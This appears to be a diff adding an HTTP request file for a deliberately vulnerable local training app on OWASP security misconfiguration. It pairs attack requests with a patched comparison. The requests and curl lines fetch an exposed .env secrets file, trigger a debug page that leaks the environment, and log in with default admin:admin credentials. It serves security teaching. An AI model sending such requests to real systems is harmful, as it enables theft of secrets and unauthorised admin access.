@@ -1,0 +1,26 @@
+### A05 — Security Misconfiguration
+
+@host = 127.0.0.1:3000
+
+### Exposed dotenv
+GET http://{{host}}/a05/.env HTTP/1.1
+Host: {{host}}
+
+### Verbose debug — full stack trace + env on error
+GET http://{{host}}/a05/debug?crash=1 HTTP/1.1
+Host: {{host}}
+
+### Default creds
+GET http://{{host}}/a05/admin HTTP/1.1
+Host: {{host}}
+Authorization: Basic YWRtaW46YWRtaW4=
+
+### Patched — same admin URL now requires a real session + headers set
+GET http://{{host}}/a05/patched/admin HTTP/1.1
+Host: {{host}}
+
+# curl:
+#   curl http://127.0.0.1:3000/a05/.env
+#   curl 'http://127.0.0.1:3000/a05/debug?crash=1'
+#   curl -u admin:admin http://127.0.0.1:3000/a05/admin
+#   curl -i http://127.0.0.1:3000/a05/patched/admin   # inspect security headers
